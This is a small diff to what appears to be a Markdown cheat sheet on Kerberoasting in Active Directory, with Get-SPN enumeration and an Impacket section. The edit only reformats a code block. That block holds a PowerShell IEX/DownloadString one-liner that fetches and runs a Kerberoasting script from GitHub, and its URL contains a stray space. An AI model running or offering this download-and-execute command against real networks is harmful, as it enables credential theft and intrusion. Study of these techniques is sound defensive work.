@@ -108,7 +108,8 @@ Get-SPN  -type user -search "sqladmin" -List yes -DomainController 192.168.1.100
 
 - Tells you the time the password was last set
 
-```powershell IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercon  tent.com/nidem/kerberoast/master/GetUserSPNs.ps1')
+```
+PowerShell IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercon  tent.com/nidem/kerberoast/master/GetUserSPNs.ps1')
 ```
 
 ### Impacket
